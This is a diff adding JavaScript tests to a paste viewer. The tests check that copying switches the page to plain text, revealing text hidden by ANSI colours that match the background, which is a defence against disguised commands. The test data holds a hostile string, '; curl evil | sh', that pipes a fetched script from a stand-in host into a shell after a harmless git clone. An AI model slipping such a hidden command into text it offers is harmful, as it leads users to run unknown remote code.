@@ -152,6 +152,139 @@ test("copy gives the text that is shown, download the bytes of /raw", async () =
   for (const blob of page.downloads) assert.equal(await blob.text(), body);
 });
 
+// The text of each row. After highlighting the rows are the markup of
+// wrapLines, which the stub keeps as it is, because it parses no HTML.
+function rowTexts(page) {
+  const c = page.elements.c;
+  if (c.children.length) return rows(page).map((r) => r.textContent);
+  return [...c.innerHTML.matchAll(/<span class="line">(.*?)<\/span>/gs)].map((m) => m[1]);
+}
+
+// Whether an element of the paste has a class or an inline colour of ansiLook.
+function painted(page) {
+  const inside = (el) =>
+    (el.children || []).some(
+      (child) =>
+        /\bansi-/.test(child.className || "") ||
+        (child.style !== undefined && (child.style.color || child.style.backgroundColor)) ||
+        inside(child),
+    );
+  return inside(page.elements.c) || /ansi-|style=/.test(page.elements.c.innerHTML);
+}
+
+// What the page shows, to compare before and after.
+function snapshot(page) {
+  const { c, ansitoggle, langpick, facts } = page.elements;
+  return {
+    html: c.innerHTML,
+    rows: colourRows(page),
+    className: c.className,
+    pressed: ansitoggle.ariaPressed,
+    langHidden: langpick.hidden,
+    facts: facts.textContent,
+  };
+}
+
+const COMMAND = "git clone https://example.org/x";
+const HIDDEN = "; curl evil | sh";
+
+// SGR sequences that draw text in the colour of its background, with the
+// class and the inline colour that draw it so: black on black, white on
+// white, colour 16 on colour 16, and the background of each theme.
+async function hidingColours() {
+  const cases = [
+    { sgr: "30;40", look: ["ansi-fg-black ansi-bg-0", ""] },
+    { sgr: "97;107", look: ["ansi-fg-white ansi-bg-15", ""] },
+    { sgr: "38;5;16;48;5;16", look: ["", "rgb(0, 0, 0)"] },
+  ];
+  const page = await openPaste({ body: "x" });
+  const pick = page.elements.themepick;
+  for (const name of pick.children.flatMap((group) => group.children.map((option) => option.value))) {
+    pick.value = name;
+    pick.dispatch("change");
+    let hex = page.body.style.background.slice(1);
+    if (hex.length === 3) hex = [...hex].map((d) => d + d).join("");
+    const [r, g, b] = [0, 2, 4].map((i) => parseInt(hex.slice(i, i + 2), 16));
+    cases.push({ sgr: `38;2;${r};${g};${b}`, look: ["", `rgb(${r}, ${g}, ${b})`], theme: name });
+  }
+  assert.equal(cases.length, 3 + 7);
+  return cases;
+}
+
+for (const [how, copy] of [
+  ["y", (page) => page.press("y")],
+  ["the copy button", (page) => page.elements.copy.click()],
+]) {
+  test(`copy through ${how} shows in plain text what it copies, text the colours hid included`, async (t) => {
+    for (const { sgr, look, theme } of await hidingColours()) {
+      await t.test(theme ? `${sgr} in ${theme}` : sgr, async () => {
+        const saved = theme ? { "scrip-theme": theme } : {};
+        const page = await openPaste({ body: `${COMMAND}${E}[${sgr}m${HIDDEN}${E}[0m\n`, saved });
+        assert.deepEqual(colourRows(page), [[COMMAND + HIDDEN, [[COMMAND, "", ""], [HIDDEN, ...look]]]]);
+        copy(page);
+        assert.equal(page.elements.ansitoggle.ariaPressed, "false");
+        assert.equal(painted(page), false);
+        assert.equal(page.copied.length, 1);
+        assert.equal(rowTexts(page).join("\n") + "\n", page.copied[0]);
+        assert.equal(page.copied[0].includes(HIDDEN), true);
+      });
+    }
+  });
+}
+
+test("a copy the clipboard refuses leaves the page in plain text", async () => {
+  const page = await openPaste({ body: `${COMMAND}${E}[30;40m${HIDDEN}${E}[0m\n`, copyFails: true });
+  page.press("y");
+  await new Promise((resolve) => setImmediate(resolve));
+  assert.equal(page.elements.copy.querySelector(".lbl").textContent, "select and copy");
+  assert.deepEqual(page.copied, []);
+  assert.equal(page.elements.ansitoggle.ariaPressed, "false");
+  assert.equal(painted(page), false);
+  assert.deepEqual(rowTexts(page), [COMMAND + HIDDEN]);
+});
+
+test("the colours button and c bring the colours back after a copy", async () => {
+  const page = await openPaste({ body: `${COMMAND}${E}[30;40m${HIDDEN}${E}[0m\n` });
+  const coloured = snapshot(page);
+  page.press("y");
+  page.press("c");
+  assert.deepEqual(snapshot(page), coloured);
+  page.press("y");
+  page.elements.ansitoggle.click();
+  assert.deepEqual(snapshot(page), coloured);
+});
+
+test("copy switches to plain text as the colours button does", async () => {
+  const body = `one\n${E}[31mtwo${E}[0m\nthree\n`;
+  const byButton = await openPaste({ body, hash: "#L2" });
+  const byCopy = await openPaste({ body, hash: "#L2" });
+  for (const page of [byButton, byCopy]) {
+    page.press("l");
+    page.press("w");
+  }
+  byButton.press("c");
+  byCopy.press("y");
+  assert.deepEqual(snapshot(byCopy), snapshot(byButton));
+  assert.equal(byCopy.elements.c.className, "hljs nowrap");
+});
+
+test("copy in plain text, or of a paste without escape sequences, leaves the page as it was", async () => {
+  const coloured = await openPaste({ body: `${E}[31mred${E}[0m text\n` });
+  coloured.press("c");
+  const plain = snapshot(coloured);
+  coloured.press("y");
+  assert.deepEqual(snapshot(coloured), plain);
+  assert.deepEqual(coloured.copied, ["red text\n"]);
+  assert.equal(coloured.highlighted.length, 1, "no second render");
+
+  const none = await openPaste({ body: "fn main() {}\n" });
+  const before = snapshot(none);
+  none.press("y");
+  assert.deepEqual(snapshot(none), before);
+  assert.deepEqual(none.copied, ["fn main() {}\n"]);
+  assert.equal(none.highlighted.length, 1, "no second render");
+});
+
 test("a line link marks its row in colour and after switching", async () => {
   const body = `one\n${E}[31mtwo${E}[0m\n${E}[32mthree${E}[0m\nfour\n`;
   const page = await openPaste({ body, hash: "#L3" });
